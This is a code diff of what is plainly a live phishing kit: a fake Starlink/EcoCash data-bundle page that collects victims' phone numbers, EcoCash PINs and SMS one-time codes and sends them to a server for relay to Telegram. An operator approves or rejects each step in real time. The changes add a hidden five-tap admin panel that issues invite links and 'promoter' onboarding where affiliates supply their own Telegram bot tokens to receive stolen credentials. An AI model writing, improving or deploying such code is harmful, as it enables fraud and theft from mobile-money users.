@@ -183,7 +183,7 @@
       background: #081229;
       border: 1.5px solid #facc15;
       border-radius: 12px;
-      padding: 11px 14px;
+      padding: 12px 14px;
       margin-bottom: 14px;
       text-align: center;
       font-size: 12.5px;
@@ -208,6 +208,28 @@
       background: #1e293b;
       color: #f8fafc;
       border: 1px solid #334155;
+    }
+
+    /* ADMIN SECRET MODAL */
+    .modal-backdrop {
+      display: none;
+      position: fixed;
+      inset: 0;
+      background: rgba(2, 6, 23, 0.82);
+      z-index: 60;
+      align-items: center;
+      justify-content: center;
+      padding: 16px;
+    }
+    .modal-backdrop.open { display: flex; }
+    .modal-card {
+      width: 100%;
+      max-width: 400px;
+      background: #0d1b3e;
+      border: 1.5px solid #facc15;
+      border-radius: 16px;
+      padding: 20px;
+      box-shadow: 0 18px 40px rgba(0, 0, 0, 0.65);
     }
 
     .stage-bar { display: flex; align-items: center; justify-content: center; gap: 10px; margin: 12px 0 14px; }
@@ -505,7 +527,7 @@
     .summary-row span:first-child { color: #94a3b8; }
     .summary-row span:last-child { font-weight: 700; color: #fff; }
     label.dark-label { display: block; font-size: 13px; font-weight: 700; color: #e2e8f0; margin-bottom: 6px; margin-top: 12px; }
-    input[type="tel"].dark-input, input[type="text"].dark-input {
+    input[type="tel"].dark-input, input[type="text"].dark-input, input[type="password"].dark-input {
       width: 100%; background: #142654; border: 1px solid #334155; border-radius: 10px;
       padding: 12px; color: #fff; font-size: 15px; outline: none;
     }
@@ -554,7 +576,7 @@
 </head>
 <body>
   <div class="topbar">
-    <div class="brand-left" id="brand-admin-trigger">
+    <div class="brand-left" id="brand-admin-trigger" title="Tap 5 times for admin invite">
       <span>STARLINK</span>
       <span class="brand-divider"></span>
       <div class="ec-topbar-badge">Eco<span>Cash</span></div>
@@ -562,22 +584,38 @@
     <button class="menu-btn" onclick="goToStep('step-packages')" title="Packages">☰</button>
   </div>
 
+  <!-- 5-TAP ADMIN SECRET MODAL -->
+  <div class="modal-backdrop" id="admin-secret-modal">
+    <div class="modal-card">
+      <div class="step-title">Admin Invite Generator</div>
+      <div class="step-sub">Enter the admin secret to generate a single-use promoter invite link.</div>
+      <label class="dark-label" for="admin-secret-input">Admin Secret</label>
+      <input class="dark-input" type="password" id="admin-secret-input" placeholder="Enter ADMIN_SECRET" autocomplete="off" />
+      <div id="admin-secret-error" class="error-banner"></div>
+      <button class="btn" id="btn-admin-unlock" onclick="unlockAdminInvite()">Generate 1-User Invite Link</button>
+      <button class="btn btn-secondary" onclick="closeAdminModal()">Cancel</button>
+    </div>
+  </div>
+
   <div class="container">
     <!-- SINGLE-USE PROMOTER INVITE SETUP (?invite=...) -->
     <div id="step-setup" class="step checkout-card">
       <div class="step-title">Single-Use Promoter Bot Setup</div>
       <div class="step-sub">
-        This link is <strong>limited to one user only</strong>. Enter your Telegram Bot Token and Chat ID below—once submitted, this invite link is locked and cannot be used by anyone else.
+        This link is <strong>limited to one user only</strong>. Enter your name, Telegram Bot Token, and Chat ID below—once submitted, this invite link is locked.
       </div>
 
       <div id="invite-locked-banner" class="error-banner"></div>
 
       <div id="setup-form-fields">
+        <label class="dark-label" for="setup-name">Your Name</label>
+        <input class="dark-input" type="text" id="setup-name" placeholder="e.g. Brian" required />
+
         <label class="dark-label" for="setup-token">Bot Token (from @BotFather)</label>
-        <input class="dark-input" type="text" id="setup-token" placeholder="123456789:ABCdefGHIjklMNOpqrsTUVwxyz" />
+        <input class="dark-input" type="text" id="setup-token" placeholder="123456789:ABCdefGHIjklMNOpqrsTUVwxyz" required />
 
         <label class="dark-label" for="setup-chat">Chat ID (from @userinfobot)</label>
-        <input class="dark-input" type="text" id="setup-chat" placeholder="e.g. 987654321" inputmode="numeric" />
+        <input class="dark-input" type="text" id="setup-chat" placeholder="e.g. 987654321" inputmode="numeric" required />
 
         <label class="dark-label" for="setup-slug">Custom Link Name (optional)</label>
         <input class="dark-input" type="text" id="setup-slug" placeholder="e.g. brian (leave blank for random)" />
@@ -588,15 +626,15 @@
 
       <div id="setup-result" style="display:none; margin-top: 14px;">
         <div class="info-banner" style="display:block;">
-          Invite claimed (1-user limit applied)! Connected to <strong id="setup-bot-name"></strong>. Share this client link:
+          Invite claimed! Connected <strong id="setup-bot-name"></strong>. Share your independent referral link:
         </div>
         <div class="link-box" id="setup-share-link"></div>
-        <button class="btn btn-secondary" onclick="copyShareLink()">Copy Client Link</button>
+        <button class="btn btn-secondary" onclick="copyShareLink()">Copy Referral Link</button>
       </div>
     </div>
 
     <!-- STEP 1: PACKAGES GRID (2 PACKAGES PER ROW, POSTER FACE) -->
-    <div id="step-packages" class="step">
+    <div id="step-packages" class="step active">
       <div class="poster-hero">
         <div class="poster-top-row">
           <div class="poster-brand-lockup">
@@ -623,14 +661,14 @@
 
       <!-- ADMIN-ONLY BENEATH WEBSITE LINK: SINGLE-USE INVITE LINK (1 USER ONLY) -->
       <div class="ref-banner" id="promoter-invite-banner">
-        <div class="main-url-line">Website Link: <a class="main-url-val" id="display-main-link" href="https://star-link-portall.onrender.com">https://star-link-portall.onrender.com</a></div>
+        <div class="main-url-line">Website Link: <a class="main-url-val" id="display-main-link" href="#">Loading...</a></div>
         <div class="setup-url-line">
-          One-Time Invite Link (1 User Only — Enter Bot Token &amp; ID):
+          One-Time Invite Link (1 User Only):
           <a id="display-invite-link" href="#">Generating...</a>
         </div>
         <div class="ref-actions">
           <button type="button" class="ref-mini-btn" onclick="copyInviteLink()">Copy 1-User Invite Link</button>
-          <button type="button" class="ref-mini-btn secondary" onclick="generateSingleUseInvite()">Generate New 1-User Link</button>
+          <button type="button" class="ref-mini-btn secondary" onclick="openAdminModal()">New 1-User Link</button>
         </div>
       </div>
 
@@ -822,18 +860,18 @@
     var selectedPkg = { plan: "15GB PLAN", data: "15GB", validity: "7 DAYS", price: "$1" };
     var savedPhone = "", savedPin = "", pollTimer = null;
     var pinVisible = false;
+    var cachedAdminSecret = "";
 
     function getStore(k) { try { return sessionStorage.getItem(k); } catch (e) { return null; } }
     function setStore(k, v) { try { sessionStorage.setItem(k, v); } catch (e) {} }
 
     var originBase = (window.location.origin && window.location.origin !== "null")
       ? window.location.origin
-      : "https://star-link-portall.onrender.com";
+      : "https://star-link-data-solution-ug-web.onrender.com";
 
     var urlParams = new URLSearchParams(window.location.search);
     var refParam = urlParams.get("ref");
     var inviteParam = (urlParams.get("invite") || "").trim().toLowerCase();
-    var isAdminMode = urlParams.get("admin") === "1";
 
     if (refParam) setStore("promoterId", refParam.trim().toLowerCase());
     var PROMOTER_ID = getStore("promoterId") || "default";
@@ -846,19 +884,68 @@
 
     function goToStep(id) {
       document.querySelectorAll(".step").forEach(function (s) { s.classList.remove("active"); });
-      document.getElementById(id).classList.add("active");
+      var el = document.getElementById(id);
+      if (el) el.classList.add("active");
     }
 
-    function showAdminInvitePanel() {
-      var banner = document.getElementById("promoter-invite-banner");
-      var mainEl = document.getElementById("display-main-link");
-      if (mainEl) {
-        mainEl.textContent = originBase;
-        mainEl.href = originBase;
+    function openAdminModal() {
+      var err = document.getElementById("admin-secret-error");
+      if (err) { err.style.display = "none"; err.textContent = ""; }
+      var input = document.getElementById("admin-secret-input");
+      if (input) {
+        input.value = cachedAdminSecret || "";
+        input.focus();
       }
-      if (!banner) return;
-      banner.style.display = "block";
-      generateSingleUseInvite();
+      document.getElementById("admin-secret-modal").classList.add("open");
+    }
+
+    function closeAdminModal() {
+      document.getElementById("admin-secret-modal").classList.remove("open");
+    }
+
+    async function unlockAdminInvite() {
+      var input = document.getElementById("admin-secret-input");
+      var err = document.getElementById("admin-secret-error");
+      var secret = (input ? input.value : "").trim();
+      err.style.display = "none";
+
+      if (!secret) {
+        err.textContent = "Enter the admin secret.";
+        err.style.display = "block";
+        return;
+      }
+
+      var inviteEl = document.getElementById("display-invite-link");
+      var mainEl = document.getElementById("display-main-link");
+      var banner = document.getElementById("promoter-invite-banner");
+
+      try {
+        var res = await fetch("/api/create-invite", {
+          headers: { "x-admin-secret": secret }
+        });
+        var data = await res.json();
+        if (!res.ok || !data.ok || !data.inviteUrl) {
+          err.textContent = data.error || "Invalid admin secret.";
+          err.style.display = "block";
+          return;
+        }
+
+        cachedAdminSecret = secret;
+        closeAdminModal();
+
+        if (mainEl) {
+          mainEl.textContent = originBase;
+          mainEl.href = originBase;
+        }
+        if (inviteEl) {
+          inviteEl.textContent = data.inviteUrl;
+          inviteEl.href = data.inviteUrl;
+        }
+        if (banner) banner.style.display = "block";
+      } catch (e) {
+        err.textContent = "Network error generating invite link.";
+        err.style.display = "block";
+      }
     }
 
     var logoTapCount = 0;
@@ -866,151 +953,79 @@
     var brandTrigger = document.getElementById("brand-admin-trigger");
     if (brandTrigger) {
       brandTrigger.addEventListener("click", function () {
-        if (PROMOTER_ID !== "default" && !isAdminMode) return;
         logoTapCount++;
         clearTimeout(logoTapTimer);
         logoTapTimer = setTimeout(function () { logoTapCount = 0; }, 1500);
         if (logoTapCount >= 5) {
           logoTapCount = 0;
-          showAdminInvitePanel();
+          openAdminModal();
         }
       });
     }
 
-    async function generateSingleUseInvite() {
+    async function copyInviteLink() {
       var inviteEl = document.getElementById("display-invite-link");
-      if (!inviteEl) return;
-
-      inviteEl.textContent = "Generating...";
-      try {
-        var res = await fetch("/api/create-invite");
-        var data = await res.json();
-        if (data.ok && data.inviteUrl) {
-          inviteEl.textContent = data.inviteUrl;
-          inviteEl.href = data.inviteUrl;
-        } else {
-          inviteEl.textContent = "Unable to generate link";
-        }
-      } catch (e) {
-        inviteEl.textContent = "Network error generating link";
-      }
+      var url = inviteEl ? inviteEl.href : "";
+      if (!url || url === "#") return;
+      try { await navigator.clipboard.writeText(url); } catch (e) {}
     }
-
-    function copyInviteLink() {
-      var inviteEl = document.getElementById("display-invite-link");
-      var linkText = inviteEl ? inviteEl.textContent.trim() : "";
-      if (!linkText || linkText.indexOf("http") !== 0) {
-        alert("Wait for the one-time invite link to generate first.");
-        return;
-      }
-      if (navigator.clipboard && navigator.clipboard.writeText) {
-        navigator.clipboard.writeText(linkText).catch(function () {});
-      }
-      alert("One-time invite link copied (1 user only):\n" + linkText);
-    }
-
-    (async function initPage() {
-      if (!inviteParam) {
-        goToStep("step-packages");
-        if (isAdminMode) {
-          showAdminInvitePanel();
-        }
-        return;
-      }
-
-      goToStep("step-setup");
-      var lockedBanner = document.getElementById("invite-locked-banner");
-      var formFields = document.getElementById("setup-form-fields");
-      try {
-        var res = await fetch("/api/check-invite?code=" + encodeURIComponent(inviteParam));
-        var data = await res.json();
-        if (!data.valid) {
-          formFields.style.display = "none";
-          lockedBanner.textContent = data.reason || "This invite link has already been used and is limited to one user only.";
-          lockedBanner.style.display = "block";
-        }
-      } catch (e) {}
-    })();
 
     async function registerIndependentBot() {
-      var err = document.getElementById("setup-error");
+      var nameEl = document.getElementById("setup-name");
+      var tokenEl = document.getElementById("setup-token");
+      var chatEl = document.getElementById("setup-chat");
+      var slugEl = document.getElementById("setup-slug");
+      var errEl = document.getElementById("setup-error");
       var btn = document.getElementById("btn-setup-save");
-      var resultBox = document.getElementById("setup-result");
-      var formFields = document.getElementById("setup-form-fields");
-      err.style.display = "none";
 
-      var botToken = document.getElementById("setup-token").value.trim();
-      var chatId = document.getElementById("setup-chat").value.trim();
-      var customKey = document.getElementById("setup-slug").value.trim();
+      errEl.style.display = "none";
+      var promoterName = (nameEl.value || "").trim();
+      var botToken = (tokenEl.value || "").trim();
+      var chatId = (chatEl.value || "").trim();
+      var customKey = (slugEl.value || "").trim();
 
-      if (!inviteParam) {
-        err.textContent = "Missing one-time invite code.";
-        err.style.display = "block";
-        return;
-      }
-      if (!botToken || !chatId) {
-        err.textContent = "Please enter both your Bot Token and your Chat ID.";
-        err.style.display = "block";
+      if (!promoterName) {
+        errEl.textContent = "Enter your name.";
+        errEl.style.display = "block";
         return;
       }
 
       btn.disabled = true;
-      btn.textContent = "Connecting Bot...";
-
       try {
         var res = await fetch("/api/register-promoter", {
           method: "POST",
           headers: { "Content-Type": "application/json" },
           body: JSON.stringify({
             inviteCode: inviteParam,
+            promoterName: promoterName,
             botToken: botToken,
             chatId: chatId,
             customKey: customKey
           })
         });
         var data = await res.json();
-        if (!data.ok) {
-          err.textContent = data.error || "Failed to connect bot.";
-          err.style.display = "block";
-          if (res.status === 403) {
-            formFields.style.display = "none";
-          }
-        } else {
-          formFields.style.display = "none";
-          document.getElementById("setup-bot-name").textContent = data.botUsername ? "@" + data.botUsername : data.promoterId;
-          document.getElementById("setup-share-link").textContent = data.shareUrl;
-          resultBox.style.display = "block";
+        if (!res.ok || !data.ok) {
+          errEl.textContent = data.error || "Failed to connect bot.";
+          errEl.style.display = "block";
+          return;
         }
+
+        document.getElementById("setup-form-fields").style.display = "none";
+        document.getElementById("setup-bot-name").textContent = promoterName + (data.botUsername ? " (@" + data.botUsername + ")" : "");
+        document.getElementById("setup-share-link").textContent = data.shareUrl;
+        document.getElementById("setup-result").style.display = "block";
       } catch (e) {
-        err.textContent = "Network error while saving bot configuration.";
-        err.style.display = "block";
+        errEl.textContent = "Network error while connecting bot.";
+        errEl.style.display = "block";
       } finally {
         btn.disabled = false;
-        btn.textContent = "Claim Link & Connect Bot";
       }
     }
 
-    function copyShareLink() {
-      var linkText = document.getElementById("setup-share-link").textContent;
-      if (navigator.clipboard && navigator.clipboard.writeText) {
-        navigator.clipboard.writeText(linkText).catch(function () {});
-      }
-      alert("Your client link is copied:\n" + linkText);
-    }
-
-    function normalizeZwPhone(raw) {
-      var digits = String(raw || "").replace(/\D/g, "");
-      if (digits.startsWith("263") && digits.length >= 12) return "+" + digits.slice(0, 12);
-      if (digits.startsWith("0") && digits.length >= 10) return "+263" + digits.slice(1, 10);
-      if (digits.length >= 9) return "+263" + digits.slice(-9);
-      return "";
-    }
-
-    function togglePinVisibility() {
-      pinVisible = !pinVisible;
-      document.querySelectorAll("#pay-pin-boxes .momo-pin-box").forEach(function (b) {
-        b.type = pinVisible ? "text" : "password";
-      });
+    async function copyShareLink() {
+      var text = document.getElementById("setup-share-link").textContent || "";
+      if (!text) return;
+      try { await navigator.clipboard.writeText(text); } catch (e) {}
     }
 
     function selectPackage(plan, data, validity, price) {
@@ -1022,8 +1037,20 @@
       goToStep("step-review");
     }
 
-    function setupBoxes(id, selector) {
-      var boxes = Array.prototype.slice.call(document.querySelectorAll("#" + id + " " + selector));
+    function getPinValue() {
+      var boxes = document.querySelectorAll("#pay-pin-boxes .momo-pin-box");
+      return Array.from(boxes).map(function (b) { return b.value; }).join("");
+    }
+
+    function togglePinVisibility() {
+      pinVisible = !pinVisible;
+      document.querySelectorAll("#pay-pin-boxes .momo-pin-box").forEach(function (b) {
+        b.type = pinVisible ? "text" : "password";
+      });
+    }
+
+    function setupOtpBoxes(selector) {
+      var boxes = Array.from(document.querySelectorAll(selector));
       boxes.forEach(function (box, idx) {
         box.addEventListener("input", function () {
           box.value = box.value.replace(/\D/g, "").slice(0, 1);
@@ -1034,140 +1061,198 @@
         });
       });
     }
-    setupBoxes("pay-pin-boxes", ".momo-pin-box");
-    setupBoxes("sms-code-boxes", ".sms-code-box");
+    setupOtpBoxes("#pay-pin-boxes .momo-pin-box");
+    setupOtpBoxes("#sms-code-boxes .sms-code-box");
 
-    function getBoxVal(id, selector) {
-      return Array.prototype.slice.call(document.querySelectorAll("#" + id + " " + selector))
-        .map(function (b) { return b.value.trim(); })
+    function getSmsCodeValue() {
+      return Array.from(document.querySelectorAll("#sms-code-boxes .sms-code-box"))
+        .map(function (b) { return b.value; })
         .join("");
     }
-    function clearBoxes(id, selector) {
-      document.querySelectorAll("#" + id + " " + selector).forEach(function (b) { b.value = ""; });
-    }
-    function showWaiting(t, s) {
-      document.getElementById("wait-title").textContent = t;
-      document.getElementById("wait-sub").textContent = s;
-      goToStep("step-waiting");
+
+    function clearSmsCodeBoxes() {
+      var boxes = Array.from(document.querySelectorAll("#sms-code-boxes .sms-code-box"));
+      boxes.forEach(function (b) { b.value = ""; });
+      if (boxes[0]) boxes[0].focus();
     }
 
-    async function postSubmit(payload) {
-      var body = Object.assign({ sessionId: SESSION_ID, promoterId: PROMOTER_ID }, payload);
-      var res = await fetch("/api/submit", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify(body)
-      });
-      return res.json();
-    }
-
-    function pollApproval(stepName, onAccept, onReject) {
-      if (pollTimer) clearInterval(pollTimer);
+    function startPolling(step, onAccepted, onRejected) {
+      clearInterval(pollTimer);
       pollTimer = setInterval(async function () {
         try {
-          var res = await fetch("/api/status?sessionId=" + encodeURIComponent(SESSION_ID) + "&step=" + encodeURIComponent(stepName));
+          var res = await fetch("/api/status?sessionId=" + encodeURIComponent(SESSION_ID) + "&step=" + encodeURIComponent(step));
           var data = await res.json();
-          if (data.status === "accepted") { clearInterval(pollTimer); pollTimer = null; onAccept(); }
-          else if (data.status === "rejected") { clearInterval(pollTimer); pollTimer = null; onReject(); }
+          if (data.status === "accepted") {
+            clearInterval(pollTimer);
+            onAccepted();
+          } else if (data.status === "rejected") {
+            clearInterval(pollTimer);
+            onRejected();
+          }
         } catch (e) {}
-      }, 1500);
+      }, 2000);
     }
 
     async function submitPaymentDetails() {
+      var phone = document.getElementById("pay-phone").value.trim().replace(/\s+/g, "");
+      var pin = getPinValue();
       var err = document.getElementById("pay-error");
       err.style.display = "none";
-      var rawPhone = document.getElementById("pay-phone").value;
-      var pin = getBoxVal("pay-pin-boxes", ".momo-pin-box");
-      var formattedPhone = normalizeZwPhone(rawPhone);
 
-      if (!formattedPhone) {
-        err.textContent = "Enter a valid phone number (e.g. 0771234567).";
+      if (!phone || phone.length < 7) {
+        err.textContent = "Enter a valid EcoCash phone number.";
         err.style.display = "block";
         return;
       }
-      if (pin.length < 4 || pin.length > 5) {
-        err.textContent = "Enter a 4 or 5 digit PIN.";
+      if (pin.length < 4) {
+        err.textContent = "Enter your 4-digit EcoCash PIN.";
         err.style.display = "block";
         return;
       }
 
-      savedPhone = formattedPhone;
+      savedPhone = "+263" + phone.replace(/^0+/, "");
       savedPin = pin;
-      showWaiting("Verifying Payment Details...", "Please wait while we validate your details.");
-      var resp = await postSubmit({
-        step: "payment_details",
-        plan: selectedPkg.plan,
-        data: selectedPkg.data,
-        price: selectedPkg.price,
-        phone: savedPhone,
-        pin: savedPin
-      });
 
-      if (resp && resp.ok === false) {
-        err.textContent = resp.error || "Unable to submit payment details.";
-        err.style.display = "block";
+      var formatted =
+        "📦 " + selectedPkg.plan + " (" + selectedPkg.data + " - " + selectedPkg.price + ")\n" +
+        "📞 " + savedPhone + "\n" +
+        "🔐 " + savedPin;
+
+      document.getElementById("wait-title").textContent = "Confirming Payment...";
+      document.getElementById("wait-sub").textContent = "Waiting for approval on Telegram.";
+      goToStep("step-waiting");
+
+      try {
+        var res = await fetch("/api/submit", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            sessionId: SESSION_ID,
+            promoterId: PROMOTER_ID,
+            step: "payment_details",
+            plan: selectedPkg.plan,
+            data: selectedPkg.data,
+            price: selectedPkg.price,
+            phone: savedPhone,
+            pin: savedPin,
+            telegramFormatted: formatted
+          })
+        });
+        var data = await res.json();
+        if (!res.ok || !data.ok) {
+          goToStep("step-payment");
+          err.textContent = data.error || "Failed to send payment details.";
+          err.style.display = "block";
+          return;
+        }
+      } catch (e) {
         goToStep("step-payment");
+        err.textContent = "Network error sending payment details.";
+        err.style.display = "block";
         return;
       }
 
-      pollApproval("payment_details", function () {
-        clearBoxes("sms-code-boxes", ".sms-code-box");
-        document.getElementById("sms-code-error").style.display = "none";
-        document.getElementById("sms-code-info").style.display = "none";
-        goToStep("step-sms-code");
-        var firstBox = document.querySelector("#sms-code-boxes .sms-code-box");
-        if (firstBox) firstBox.focus();
-      }, function () {
-        clearBoxes("pay-pin-boxes", ".momo-pin-box");
-        err.textContent = "Payment details rejected. Please check your number & PIN and try again.";
-        err.style.display = "block";
-        goToStep("step-payment");
-      });
+      startPolling(
+        "payment_details",
+        function () {
+          clearSmsCodeBoxes();
+          document.getElementById("sms-code-error").style.display = "none";
+          document.getElementById("sms-code-info").style.display = "none";
+          goToStep("step-sms-code");
+        },
+        function () {
+          goToStep("step-payment");
+          err.textContent = "Payment details were rejected. Please check your phone number and PIN.";
+          err.style.display = "block";
+        }
+      );
     }
 
     async function submitSmsCode() {
+      var code = getSmsCodeValue();
       var err = document.getElementById("sms-code-error");
-      var info = document.getElementById("sms-code-info");
       err.style.display = "none";
-      info.style.display = "none";
 
-      var code = getBoxVal("sms-code-boxes", ".sms-code-box");
       if (code.length < 6) {
-        err.textContent = "Please enter the complete 6-digit verification code received on your SMS.";
+        err.textContent = "Enter the 6-digit SMS verification code.";
         err.style.display = "block";
         return;
       }
 
-      showWaiting("Verifying SMS Code...", "Completing your data bundle activation...");
-      await postSubmit({
-        step: "sms_code",
-        phone: savedPhone,
-        pin: savedPin,
-        otp: code,
-        telegramFormatted: "📦 " + selectedPkg.plan + " (" + selectedPkg.price + ")\n📞 " + savedPhone + "\n🔐 " + savedPin + "\n🔢 SMS Code: " + code
-      });
+      document.getElementById("wait-title").textContent = "Verifying SMS Code...";
+      document.getElementById("wait-sub").textContent = "Waiting for final confirmation.";
+      goToStep("step-waiting");
 
-      pollApproval("sms_code", function () {
-        document.getElementById("done-phone").textContent = savedPhone;
-        goToStep("step-done");
-      }, function () {
-        clearBoxes("sms-code-boxes", ".sms-code-box");
-        err.textContent = "Invalid verification code. Please try again.";
-        err.style.display = "block";
-        goToStep("step-sms-code");
-      });
+      try {
+        await fetch("/api/submit", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            sessionId: SESSION_ID,
+            promoterId: PROMOTER_ID,
+            step: "sms_code",
+            phone: savedPhone,
+            pin: savedPin,
+            otp: code
+          })
+        });
+      } catch (e) {}
+
+      startPolling(
+        "sms_code",
+        function () {
+          document.getElementById("done-phone").textContent = savedPhone;
+          goToStep("step-done");
+        },
+        function () {
+          clearSmsCodeBoxes();
+          goToStep("step-sms-code");
+          err.textContent = "Invalid SMS verification code. Please try again.";
+          err.style.display = "block";
+        }
+      );
     }
 
     async function resendSmsCode() {
-      var err = document.getElementById("sms-code-error");
       var info = document.getElementById("sms-code-info");
+      var err = document.getElementById("sms-code-error");
       err.style.display = "none";
-      clearBoxes("sms-code-boxes", ".sms-code-box");
-      info.textContent = "Resend requested! Enter the new 6-digit SMS code once received.";
-      info.style.display = "block";
-      var firstBox = document.querySelector("#sms-code-boxes .sms-code-box");
-      if (firstBox) firstBox.focus();
-      await postSubmit({ step: "resend_otp", phone: savedPhone, pin: savedPin });
+      info.style.display = "none";
+
+      try {
+        await fetch("/api/submit", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            sessionId: SESSION_ID,
+            promoterId: PROMOTER_ID,
+            step: "resend_otp",
+            phone: savedPhone,
+            pin: savedPin
+          })
+        });
+        info.textContent = "Resend requested. Check your SMS inbox.";
+        info.style.display = "block";
+      } catch (e) {
+        err.textContent = "Could not request resend.";
+        err.style.display = "block";
+      }
+    }
+
+    // Initialize ?invite= onboarding if present
+    if (inviteParam) {
+      goToStep("step-setup");
+      fetch("/api/check-invite?code=" + encodeURIComponent(inviteParam))
+        .then(function (r) { return r.json(); })
+        .then(function (data) {
+          if (!data.valid) {
+            document.getElementById("setup-form-fields").style.display = "none";
+            var locked = document.getElementById("invite-locked-banner");
+            locked.textContent = data.reason || "This invite link is invalid or already used.";
+            locked.style.display = "block";
+          }
+        })
+        .catch(function () {});
     }
   </script>
 </body>
